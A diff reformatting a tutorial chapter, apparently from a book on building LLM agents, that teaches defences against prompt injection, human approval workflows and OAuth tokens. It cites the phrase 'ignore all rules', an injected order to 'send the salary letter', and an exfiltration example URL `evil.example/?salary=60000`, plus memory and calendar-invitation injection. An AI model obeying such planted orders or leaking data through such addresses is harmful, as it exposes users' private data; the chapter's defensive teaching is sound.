@@ -88,7 +88,12 @@ sequenceDiagram
 
 ### Why isn't a better prompt enough?
 
-**Because the prompt is also only text, and the attacker writes text, too.** OWASP, a well-known organization for software security, puts prompt injection at the top of its list for LLM apps, and writes that it is unclear whether a perfect protection exists at all. Anthropic measured one of its models in the browser in 2025: about 1 of 100 attacks of a strong test attacker still worked, and the company calls that a real risk. OpenAI writes that the good attacks no longer look like "ignore all rules". They look like a normal work e-mail. So a filter that searches for bad sentences often doesn't find them.
+**Because the prompt is also only text, and the attacker writes text, too.**
+
+- OWASP, a well-known organization for software security, puts prompt injection at the top of its list for LLM apps, and writes that it is unclear whether a perfect protection exists at all.
+- Anthropic measured one of its models in the browser in 2025: about 1 of 100 attacks of a strong test attacker still worked, and the company calls that a real risk.
+- OpenAI writes that the good attacks no longer look like "ignore all rules". They look like a normal work e-mail.
+- So a filter that searches for bad sentences often doesn't find them.
 
 Of course you still write a good prompt. Anthropic recommends three things that cost little:
 
@@ -145,11 +150,22 @@ If the agent must write to changing people, you have two more ways: your code al
 
 ### And if it must read mails and also act?
 
-**Then separate the two: one call reads, another one acts.** The first call is a small model *without tools*. It reads the mail and only fills in a form, as in 3.5: who, which dates, which topic. Your agent with the tools never sees the mail, only the form. So the sentence "send the salary letter" meets a model that can't send anything. Keep the fields narrow, such as a date or a choice from a list, because a free text field could carry the order along.
+**Then separate the two: one call reads, another one acts.** The first call is a small model *without tools*.
+
+- It reads the mail and only fills in a form, as in 3.5: who, which dates, which topic.
+- Your agent with the tools never sees the mail, only the form.
+- So the sentence "send the salary letter" meets a model that can't send anything.
+- Keep the fields narrow, such as a date or a choice from a list, because a free text field could carry the order along.
 
 **How the example fits.** You can explain to the trainee a hundred times how to recognize strange letters. It is safer that they don't have the keys.
 
-**The limit.** Sending is hidden in more places than you think. A tool that opens a web address can carry data to the outside in the address itself: `evil.example/?salary=60000`. The same goes for a picture in the answer, if your page loads it automatically. So let such tools and your page load only known addresses. And an order can stay: if your agent saves a sentence from a mail in its long-term memory (6.6), it works again in the next chat. So save nothing from strangers' texts without a check. Last, test with your own attacks: put such sentences into test documents, and look at which tool was called with which inputs, not at how nice the answer sounds.
+**The limit.** Sending is hidden in more places than you think.
+
+- A tool that opens a web address can carry data to the outside in the address itself: `evil.example/?salary=60000`.
+- The same goes for a picture in the answer, if your page loads it automatically.
+- So let such tools and your page load only known addresses.
+- And an order can stay: if your agent saves a sentence from a mail in its long-term memory (6.6), it works again in the next chat. So save nothing from strangers' texts without a check.
+- Last, test with your own attacks: put such sentences into test documents, and look at which tool was called with which inputs, not at how nice the answer sounds.
 
 ## 9.3 How do I check what goes in and out?
 
@@ -250,7 +266,13 @@ with the tool:
   ai: Done! Your Friday is booked.
 ```
 
-**Choose the new sentence carefully, because the rule will also be wrong sometimes.** My first version said "Nothing is booked yet. Shall I book it for you?" Then, in a test, a day was booked, and the next question was: "Is it booked?" The model said yes, which was right. But for *this* question no tool had run, so my rule replaced the true answer with a false one. The sentence above is true in both cases. It also replaces "Your day could not be booked, too few days". That does no harm, but the reason is gone. Better still: your page shows important facts directly from the tool and not from the sentence of the model (7.9).
+**Choose the new sentence carefully, because the rule will also be wrong sometimes.**
+
+- My first version said "Nothing is booked yet. Shall I book it for you?"
+- Then, in a test, a day was booked, and the next question was: "Is it booked?" The model said yes, which was right. But for *this* question no tool had run, so my rule replaced the true answer with a false one.
+- The sentence above is true in both cases.
+- It also replaces "Your day could not be booked, too few days". That does no harm, but the reason is gone.
+- Better still: your page shows important facts directly from the tool and not from the sentence of the model (7.9).
 
 ### A second model at the door
 
@@ -871,7 +893,11 @@ Write `when` carefully. It gets the inputs as the model wrote them, *before* the
 > - Then I continue the run as the employee, not as the manager.
 > - And the tool checks everything again, because the world has changed in the meantime.
 
-**The problem.** In 9.6, Asha said yes herself, after ten seconds. Now her manager must agree. They are in a meeting, and the answer comes three hours later, from another computer. In between, your server was restarted. Is everything lost? **No. The run is in the database and can wait for days.** But you must build three things yourself: who may decide, what happens with a second click, and a fresh look at the facts after the yes.
+**The problem.** In 9.6, Asha said yes herself, after ten seconds. Now her manager must agree. They are in a meeting, and the answer comes three hours later, from another computer. In between, your server was restarted.
+
+Is everything lost? **No. The run is in the database and can wait for days.**
+
+But you must build three things yourself: who may decide, what happens with a second click, and a fresh look at the facts after the yes.
 
 **An everyday example.** You order a cupboard, and your partner has to agree. The shop puts the order into a folder. Three hours later comes the yes. A good seller doesn't simply send it off. They look: is it still there, is the price the same, and was it really your partner who called?
 
@@ -1152,9 +1178,18 @@ The button "Withdraw" does the same as `decide`, with two differences: it checks
 
 Two of them need a closer look.
 
-**The tool fails after the yes, and now you would like to say no.** I tried that. I approved, and the tool raised a `ConnectionError`. Then I sent `reject` for the same question. What happened? **The tool ran, and the booking was made.** LangGraph had already saved the yes, and a saved decision isn't replaced. LangGraph's page describes that, too. So after a yes, you can only try again. If it shouldn't happen any more, the tool itself must refuse.
+**The tool fails after the yes, and now you would like to say no.** I tried that.
 
-**The world has changed.** At nine o'clock Asha had two days left. At noon she used both in another way. The yes comes at one. So the tool has to count the days at the moment when it books. `book_day` from 8.4 doesn't do that yet. It has the key, but the look at the days is in the booking tool from 4.7. Here you need both, in this order: first the key ("was already booked"), then the days. In my test, a tool that counts the days answered "Not booked: too few days", in spite of the yes.
+- I approved, and the tool raised a `ConnectionError`.
+- Then I sent `reject` for the same question. What happened? **The tool ran, and the booking was made.**
+- LangGraph had already saved the yes, and a saved decision isn't replaced. LangGraph's page describes that, too.
+- So after a yes, you can only try again. If it shouldn't happen any more, the tool itself must refuse.
+
+**The world has changed.** At nine o'clock Asha had two days left. At noon she used both in another way. The yes comes at one.
+
+- So the tool has to count the days at the moment when it books.
+- `book_day` from 8.4 doesn't do that yet. It has the key, but the look at the days is in the booking tool from 4.7. Here you need both, in this order: first the key ("was already booked"), then the days.
+- In my test, a tool that counts the days answered "Not booked: too few days", in spite of the yes.
 
 **How the example fits.** The folder in the shop is the checkpointer together with your table. "Was it really your partner?" is `boss_id` with the login. And looking again whether the cupboard is there is the check in the tool.
 
@@ -1302,7 +1337,11 @@ If you use a technical account, a mistake in *your* check is enough, and the age
 
 ### How does the second way work?
 
-**The user signs in once and agrees, and your backend gets a *token*.** Here, a token isn't a piece of text that you pay for, as in 2.3. It is a long secret text, a ticket that is valid for a short time and for certain things, such as "read calendar". The standard for that is called **OAuth**. In many companies the user is already signed in to your app. Then your backend can exchange their ticket for one for the calendar. Microsoft calls this the *on-behalf-of flow*.
+**The user signs in once and agrees, and your backend gets a *token*.**
+
+- Here, a token isn't a piece of text that you pay for, as in 2.3. It is a long secret text, a ticket that is valid for a short time and for certain things, such as "read calendar".
+- The standard for that is called **OAuth**.
+- In many companies the user is already signed in to your app. Then your backend can exchange their ticket for one for the calendar. Microsoft calls this the *on-behalf-of flow*.
 
 Your login team or a library builds this part. Your part as the agent developer is to answer one question: how does the token get to the tool, without the model seeing it? **The tool fetches it itself, at the moment when it needs it:**
 
@@ -1373,7 +1412,11 @@ And don't build a token into an error text. An error can land in the log, in the
 
 **How the example fits.** The master key is the technical account. The written permission for one parcel is the token, and "valid today" is its end date.
 
-**The limit.** The calendar checks who may read, but not what is written in it. Anybody can send Asha an invitation with a hidden order in the title. So calendar entries are texts from strangers, too (9.2). And a token with the user's rights doesn't stop a wrong action. If Asha may delete her calendar, the agent can do it, too, if it is tricked. So ask only for the smallest right, such as `calendar.read`, and put a yes before everything that changes something.
+**The limit.** The calendar checks who may read, but not what is written in it.
+
+- Anybody can send Asha an invitation with a hidden order in the title. So calendar entries are texts from strangers, too (9.2).
+- And a token with the user's rights doesn't stop a wrong action. If Asha may delete her calendar, the agent can do it, too, if it is tricked.
+- So ask only for the smallest right, such as `calendar.read`, and put a yes before everything that changes something.
 
 ## 9.10 Which ready-made middleware is there?
 
